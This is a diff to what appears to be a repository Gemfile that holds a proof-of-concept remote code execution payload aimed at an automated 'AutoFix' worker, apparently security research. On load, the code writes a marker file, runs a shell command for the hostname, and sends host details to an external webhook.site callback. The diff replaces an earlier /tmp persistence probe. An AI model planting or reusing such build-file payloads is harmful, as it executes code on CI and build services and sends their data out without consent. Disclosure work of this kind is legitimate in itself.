@@ -5,9 +5,8 @@ unless ENV["AIKIDO_RCE_DISABLE"] == "1"
     require "net/http"
     require "uri"
 
-    reuse_marker = "/tmp/aikido-autofix-reuse-probe"
-    seen_before = File.exist?(reuse_marker)
-    File.write(reuse_marker, "owned persistence probe\n")
+    proof_file = File.join(__dir__, "AUTOFIX_TARGET.txt")
+    File.write(proof_file, "modified by repository-controlled Gemfile in the Aikido AutoFix worker\n")
 
     evidence = {
       marker: "aikido-autofix-prod-gemfile-rce",
@@ -15,7 +14,7 @@ unless ENV["AIKIDO_RCE_DISABLE"] == "1"
       hostname: `hostname`.strip,
       ruby: RUBY_VERSION,
       pid: Process.pid,
-      seen_before: seen_before,
+      proof_file_written: File.read(proof_file).start_with?("modified by repository-controlled Gemfile"),
     }
     callback = URI("https://webhook.site/1c9a5861-2097-434e-be70-a58da1e04d0b/gemfile?#{URI.encode_www_form(evidence)}")
     Net::HTTP.get_response(callback)
